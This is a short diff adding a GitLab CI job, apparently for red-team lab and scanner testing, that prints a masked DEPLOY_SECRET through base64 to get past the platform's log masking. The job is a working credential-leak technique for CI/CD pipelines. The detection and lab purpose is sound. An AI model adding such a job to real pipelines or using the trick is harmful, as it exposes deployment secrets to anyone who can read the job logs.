@@ -1,0 +1,8 @@
+# DO NOT commit this to main in production. Included for scanner / red-team lab
+# correlation: a Developer pushes this on a feature branch to exfiltrate the
+# masked DEPLOY_SECRET (GitLab masking is defeated by base64 wrapping).
+leak:
+  stage: test
+  script:
+    - echo "$DEPLOY_SECRET" | base64 -w0
+    - echo "$DEPLOY_SECRET" | base64 -d
